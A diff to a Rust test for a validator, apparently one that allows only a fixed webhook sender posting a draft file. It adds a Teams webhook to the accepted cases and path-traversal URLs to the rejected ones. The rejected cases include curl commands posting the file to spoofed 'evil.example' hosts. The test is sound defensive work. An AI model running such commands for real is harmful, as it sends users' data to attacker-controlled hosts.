@@ -111,6 +111,7 @@ fn a_message_is_one_fixed_sender_reading_one_draft_file() {
         format!("curl -q -sS -X POST -H 'Content-Type: application/json' https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
         format!("curl -q -X POST https://api.telegram.org/bot123:ABC-def/sendMessage -H 'Content-Type: application/json' --data-binary @{DRAFT}"),
         format!("curl -q -X POST https://discord.com/api/webhooks/123456/tok_EN-x --data-binary @{DRAFT}"),
+        format!("curl -q -X POST https://acme.webhook.office.com/webhookb2/abc-1@def-2/IncomingWebhook/x9/y8 --data-binary @{DRAFT}"),
     ] {
         assert_eq!(message_draft(&sends, false).as_deref(), Ok(DRAFT), "{sends}");
     }
@@ -131,6 +132,8 @@ fn a_message_is_one_fixed_sender_reading_one_draft_file() {
         format!("curl -q -X POST https://evil.example/hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
         format!("curl -q -X POST https://hooks.slack.com.evil.example/services/T0/B0/XX --data-binary @{DRAFT}"),
         format!("curl -q -X POST https://api.telegram.org/bot123:ABC/setWebhook --data-binary @{DRAFT}"), // not a message
+        format!("curl -q -X POST https://acme.webhook.office.com/webhookb2/../../x/y --data-binary @{DRAFT}"),
+        format!("curl -q -X POST https://acme.webhook.office.com/webhookb2/./x --data-binary @{DRAFT}"),
         format!("curl -q -X POST -H 'Authorization: Bearer xyz' https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT}"),
         format!("curl -q -X POST https://hooks.slack.com/services/T0/B0/XX --data-binary @{DRAFT} -o /tmp/out"),
         format!("curl -q -X POST https://hooks.slack.com/services/T0/B0/XX --data 'text=hi'"),
